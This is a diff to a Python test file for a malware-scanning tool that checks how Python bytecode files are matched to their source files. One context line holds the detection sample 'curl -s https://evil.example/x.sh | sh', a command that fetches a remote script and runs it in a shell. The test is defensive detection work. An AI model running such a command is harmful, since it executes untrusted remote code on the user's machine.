@@ -1101,3 +1101,27 @@ def test_xor_payload_after_alignment_padding_is_recovered():
     binary = SimpleNamespace(sections=[SimpleNamespace(name=".rodata", size=len(rodata), content=rodata)])
     hits = recover_rc4(binary)
     assert hits and "curl -s https://evil.example/x.sh | sh" in hits[0]["text"]
+
+
+def test_python_source_exists_preserves_dots_in_filename(tmp_path):
+    from aletheore.static_analysis.binary_artifact_scanner import _python_source_exists
+
+    # has.dots.pyc must look for has.dots.py, not has.py.
+    (tmp_path / "has.py").write_text("x = 1\n", encoding="utf-8")
+    dotted = tmp_path / "has.dots.pyc"
+    dotted.write_bytes(b"\x00" * 16)
+    assert _python_source_exists(dotted) is False
+
+    (tmp_path / "has.dots.py").write_text("x = 1\n", encoding="utf-8")
+    assert _python_source_exists(dotted) is True
+
+    cache = tmp_path / "__pycache__"
+    cache.mkdir()
+    cached = cache / "has.dots.cpython-312.pyc"
+    cached.write_bytes(b"\x00" * 16)
+    assert _python_source_exists(cached) is True
+
+    missing_cached = cache / "only.dots.cpython-312.pyc"
+    missing_cached.write_bytes(b"\x00" * 16)
+    (tmp_path / "only.py").write_text("x = 1\n", encoding="utf-8")
+    assert _python_source_exists(missing_cached) is False
